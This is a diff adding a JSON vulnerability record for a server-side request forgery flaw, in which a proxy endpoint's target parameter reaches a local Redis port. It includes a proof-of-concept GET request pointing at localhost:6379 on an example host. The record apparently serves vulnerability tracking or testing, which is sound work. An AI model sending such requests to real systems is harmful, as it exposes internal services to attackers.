@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0017",
+  "vuln_type": "ssrf",
+  "cwe": "CWE-918",
+  "title": "代理接口访问本机 Redis",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "proxy.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://proxy.example.com/api/proxy?target=http%3A%2F%2Flocalhost%3A6379%2F",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://proxy.example.com/"
+    },
+    "query": {"target": "http://localhost:6379/"},
+    "client_ip": "203.0.113.90"
+  },
+  "description": "target 参数可访问本机服务端口"
+}
